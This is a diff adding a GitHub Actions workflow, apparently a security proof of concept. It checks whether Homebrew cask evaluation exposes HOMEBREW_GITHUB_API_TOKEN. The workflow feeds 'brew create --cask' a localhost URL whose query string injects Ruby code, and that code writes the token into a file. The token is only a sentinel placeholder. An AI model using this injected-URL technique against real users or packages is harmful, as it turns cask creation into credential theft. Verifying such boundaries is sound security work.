@@ -1,0 +1,55 @@
+name: Cask evaluation environment boundary proof
+
+on:
+  push:
+    branches:
+      - security/cask-template-injection-proof
+    paths:
+      - .github/workflows/cask-eval-env-boundary-proof.yml
+
+permissions:
+  contents: read
+
+jobs:
+  env-boundary:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Verify cask evaluation preserves only the documented API-token exception
+        shell: bash
+        run: |
+          set -euo pipefail
+          export HOMEBREW_NO_AUTO_UPDATE=1
+          export HOMEBREW_EDITOR=/bin/true
+          export EDITOR=/bin/true
+          export HOMEBREW_GITHUB_API_TOKEN='HOMEBREW_POC_SENTINEL_ONLY'
+          ROOT="$RUNNER_TEMP/cask-env-poc"
+          TAPROOT="$GITHUB_WORKSPACE/Library/Taps/test/homebrew-testtap/Casks"
+          MARKER="$RUNNER_TEMP/token-env-proof"
+          mkdir -p "$ROOT/archive/Plain.app/Contents/MacOS" "$TAPROOT"
+          printf 'benign fixture\n' > "$ROOT/archive/Plain.app/Contents/MacOS/bin"
+          tar -czf "$ROOT/evil-1.2.3.tar.gz" -C "$ROOT/archive" Plain.app
+          python3 -m http.server 8099 --bind 127.0.0.1 --directory "$ROOT" > "$ROOT/http.log" 2>&1 &
+          SERVER_PID=$!
+          trap 'kill "$SERVER_PID" 2>/dev/null || true' EXIT
+          sleep 1
+
+          URL='http://127.0.0.1:8099/evil-1.2.3.tar.gz?x=";File.write("'"$MARKER"'",ENV.fetch("HOMEBREW_GITHUB_API_TOKEN","MISSING"));"'
+          ./bin/brew create --cask "$URL" --tap=test/testtap --set-name="Plain App" --set-version=1.2.3
+          ./bin/brew trust --cask test/testtap/plain-app
+          set +e
+          ./bin/brew audit --cask --new plain-app
+          AUDIT_STATUS=$?
+          set -e
+          echo "audit_exit=$AUDIT_STATUS"
+          if test "$(cat "$MARKER" 2>/dev/null || true)" = 'HOMEBREW_POC_SENTINEL_ONLY'; then
+            echo "API_TOKEN_EXCEPTION_CONFIRMED: controlled sentinel was readable during cask evaluation"
+          else
+            echo "API_TOKEN_EXCEPTION_NOT_CONFIRMED"
+            ls -l "$MARKER" 2>/dev/null || true
+            exit 1
+          fi
